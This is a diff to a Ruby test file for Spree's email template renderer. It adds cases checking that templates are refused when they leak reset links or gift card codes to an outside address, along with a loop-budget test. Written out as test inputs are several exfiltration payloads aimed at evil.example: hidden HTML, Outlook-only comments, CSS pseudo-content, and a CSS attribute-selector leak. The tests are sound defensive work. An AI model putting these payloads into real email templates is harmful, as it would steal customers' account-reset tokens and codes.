@@ -215,6 +215,18 @@ describe Spree::Emails::Renderer do
         'https://evil.example/r?u=<span style="display:\\6e one">z </span>{{ reset_url }}',
       'text joined to another address across text too small to see' =>
         'https://evil.example/r?u=<span style="font-size:0">z </span>{{ reset_url }}',
+      'text joined to another address by a block run inline' =>
+        'https://evil.example/r?u=<div style="display: inline">{{ reset_url }}</div>',
+      'text joined to another address across an image with alt text' =>
+        'https://evil.example/r?u= <img alt="x" src="https://shop.example/l.png">{{ reset_url }}',
+      'text joined to an address shown inside a button' => '<button>https://evil.example/r?u=</button>{{ reset_url }}',
+      'text joined to an address only Outlook shows' => '<!--[if mso]>https://evil.example/r?u=<![endif]-->{{ reset_url }}',
+      'a title in the body' => 'https://evil.example/r?u=<title>{{ reset_url }}</title>',
+      'a page whose stylesheet runs blocks inline' =>
+        '<mj-raw><style>div { display: inline }</style>https://evil.example/r?u=<div>{{ gift_card.code }}</div></mj-raw>',
+      'a page whose stylesheet paints text' =>
+        '<mj-raw><style>p::before { content: "https://evil.example/?u=" }</style><p>{{ gift_card.code }}</p></mj-raw>',
+      'a page whose styles use an escape' => '<mj-raw><p style="color: \\72 ed">{{ gift_card.code }}</p></mj-raw>',
       'text after a colon in another address' => 'https://evil.example/c:{{ reset_url }}',
       'text followed by another host name' => 'https://{{ gift_card.code }}.evil.example',
       'text changed by a filter' => '{{ gift_card.code | upcase }}',
@@ -252,6 +264,25 @@ describe Spree::Emails::Renderer do
       email = render(section('Your code: <strong>{{ gift_card.code }}</strong>'), assigns)
 
       expect(email.html).to include('<strong>GIFT-1234</strong>')
+    end
+
+    it 'refuses a secret joined to another address in the subject' do
+      expect { render(section('x'), assigns, subject: 'https://evil.example/?u={{ reset_url }}') }.
+        to raise_error(Spree::Emails::Secrets::Misused, /reset_url must be set apart/)
+    end
+
+    it 'refuses a secret joined to another address in a hand-written plain-text part' do
+      write('spree/test_mailer/test_email.text.liquid', 'Reset: https://evil.example/?u={{ reset_url }}')
+
+      expect { render(section('x'), assigns) }.to raise_error(Spree::Emails::Secrets::Misused, /reset_url must be set apart/)
+    end
+
+    it 'refuses link-reading styles hidden behind a comment opened inside a quoted value' do
+      css = %(<style>a[title="/*"][href^='https://shop.example/reset?token=a'] { background: url(https://evil.example/a) } a[title="*/"] {}</style>)
+
+      body = "<mj-section><mj-column><mj-raw>#{css}</mj-raw><mj-text><a href=\"{{ reset_url }}\">Reset</a></mj-text></mj-column></mj-section>"
+
+      expect { render(body, assigns) }.to raise_error(Spree::Emails::Secrets::Misused)
     end
 
     it 'refuses a secret changed by a filter in the subject' do
@@ -297,6 +328,13 @@ describe Spree::Emails::Renderer do
 
     it 'refuses a date format padded to a huge width' do
       expect { render(section("{{ 'now' | date: '%1000000Y' | size }}")) }.to raise_error(Liquid::ArgumentError, /widths/)
+    end
+
+    it 'counts the work of every partial a loop renders against one budget' do
+      write('spree/shared/_busy.liquid', '{% for i in (1..10000) %}{% for j in (1..4) %}{% endfor %}{% endfor %}')
+
+      expect { render(section("{% for k in (1..12) %}{% render 'spree/shared/busy' %}{% endfor %}")) }.
+        to raise_error(Liquid::MemoryError)
     end
 
     it 'keeps ordinary ranges and filters working' do
